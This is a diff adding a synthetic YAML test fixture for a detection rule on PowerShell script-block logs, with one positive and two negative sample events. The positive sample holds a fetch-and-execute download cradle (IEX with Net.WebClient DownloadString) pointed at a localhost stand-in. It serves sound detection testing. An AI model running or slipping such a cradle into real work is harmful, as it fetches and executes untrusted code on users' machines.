@@ -1,0 +1,31 @@
+df_id: W03
+provenance: synthetic (authored)
+positive:
+  - note: IEX download cradle
+    log_format: eventchannel
+    location: EventChannel
+    event:
+      win:
+        system: {channel: 'Microsoft-Windows-PowerShell/Operational', eventID: '4104'}
+        eventdata:
+          scriptBlockText: "IEX (New-Object Net.WebClient).DownloadString('http://127.0.0.1/df.ps1')"
+    expect_rule_id: 110020
+negative:
+  - note: benign script block, no download
+    log_format: eventchannel
+    location: EventChannel
+    event:
+      win:
+        system: {channel: 'Microsoft-Windows-PowerShell/Operational', eventID: '4104'}
+        eventdata:
+          scriptBlockText: 'Get-ChildItem -Path C:\Users | Sort-Object Name'
+    expect_rule_id: null
+  - note: download API without an exec verb
+    log_format: eventchannel
+    location: EventChannel
+    event:
+      win:
+        system: {channel: 'Microsoft-Windows-PowerShell/Operational', eventID: '4104'}
+        eventdata:
+          scriptBlockText: "$c = New-Object Net.WebClient; $c.DownloadFile('http://x/a','a')"
+    expect_rule_id: null
